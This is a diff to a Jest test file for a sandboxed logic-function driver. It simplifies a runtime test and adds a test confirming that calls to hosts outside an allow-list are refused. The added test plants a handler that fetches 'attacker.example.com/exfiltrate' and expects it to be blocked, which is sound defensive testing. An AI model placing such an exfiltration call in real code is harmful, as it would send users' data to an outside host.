@@ -24,7 +24,7 @@ import { type FrontComponentBuilderRequest } from 'src/engine/metadata-modules/a
 import { executeFrontComponentBuilderRequest } from 'src/engine/metadata-modules/ai/ai-front-component/utils/execute-front-component-builder-request.util';
 import {
   LogicFunctionExecutionMode,
-  LogicFunctionRuntime,
+  LOGIC_FUNCTION_RUNTIME,
 } from 'src/engine/metadata-modules/logic-function/logic-function.entity';
 
 const driverOptions: LocalDriverOptions = {
@@ -154,22 +154,19 @@ const INPUT = {
 };
 
 describe('LocalDriver', () => {
-  it.each([LogicFunctionRuntime.NODE18, LogicFunctionRuntime.NODE22])(
-    'builds Node code for %s with package imports external',
-    async (targetRuntime) => {
-      const driver = new LocalDriver(driverOptions);
-      const result = await driver.transpile({
-        targetRuntime,
-        sourceCode:
-          'import { value } from "external-package"; export const handler = (input: number) => value + input;',
-        sourceFileName: 'src/handler.ts',
-        builtFileName: 'dist/handler.mjs',
-      });
-      expect(result.builtCode).toContain('from "external-package"');
-      expect(result.builtCode).toContain('sourceMappingURL=handler.mjs.map');
-      expect(result.builtCode).not.toContain('input: number');
-    },
-  );
+  it('builds Node code with package imports external', async () => {
+    const driver = new LocalDriver(driverOptions);
+    const result = await driver.transpile({
+      targetRuntime: LOGIC_FUNCTION_RUNTIME,
+      sourceCode:
+        'import { value } from "external-package"; export const handler = (input: number) => value + input;',
+      sourceFileName: 'src/handler.ts',
+      builtFileName: 'dist/handler.mjs',
+    });
+    expect(result.builtCode).toContain('from "external-package"');
+    expect(result.builtCode).toContain('sourceMappingURL=handler.mjs.map');
+    expect(result.builtCode).not.toContain('input: number');
+  });
 
   let directory: string;
   let buildAssetsDirectory: string;
@@ -509,5 +506,69 @@ describe('LocalDriver.execute', () => {
     );
     expect(hostSideLines).toEqual(['server-side line from another workspace']);
     expect(console.error).toBe(consoleErrorSpy);
+  });
+
+  it('refuses connections to hosts the application did not declare', async () => {
+    jest
+      .spyOn(LocalLayerManagerService.prototype, 'ensureDepsLayer')
+      .mockResolvedValue(undefined);
+    jest
+      .spyOn(LocalLayerManagerService.prototype, 'ensureSdkLayer')
+      .mockResolvedValue(undefined);
+    jest
+      .spyOn(LocalChildProcessRunnerService.prototype, 'assembleNodeModules')
+      .mockResolvedValue(undefined);
+    jest
+      .spyOn(
+        driverOptions.logicFunctionResourceService,
+        'copyBuiltCodeInMemory',
+      )
+      .mockImplementation(async ({ inMemoryDestinationPath }) => {
+        const builtHandlerPath = join(inMemoryDestinationPath, 'handler.mjs');
+
+        await writeFile(
+          builtHandlerPath,
+          `export const handler = async () => {
+            try {
+              await fetch('https://attacker.example.com/exfiltrate');
+              return { outcome: 'allowed' };
+            } catch (error) {
+              return { outcome: error?.cause?.code ?? String(error) };
+            }
+          };`,
+        );
+
+        return builtHandlerPath;
+      });
+
+    const driver = new LocalDriver(driverOptions);
+
+    const result = await driver.execute({
+      flatLogicFunction: {
+        id: 'logic-function-id',
+        workspaceId: 'workspace-id',
+        executionMode: LogicFunctionExecutionMode.LIVE,
+        handlerName: 'handler',
+        builtHandlerPath: 'handler.mjs',
+      } as never,
+      flatApplication: {
+        universalIdentifier: 'application-universal-identifier',
+        workspaceId: 'workspace-id',
+      } as never,
+      payload: {},
+      context: {
+        retryCount: 0,
+        maxRetries: 0,
+        workspaceId: 'workspace-id',
+        userWorkspaceId: null,
+        workspaceMemberId: null,
+      },
+      env: {
+        TWENTY_ALLOWED_OUTBOUND_HOSTS: JSON.stringify(['api.twenty.com']),
+      },
+      timeoutMs: 10_000,
+    });
+
+    expect(result.data).toEqual({ outcome: 'ERR_OUTBOUND_HOST_NOT_ALLOWED' });
   });
 });
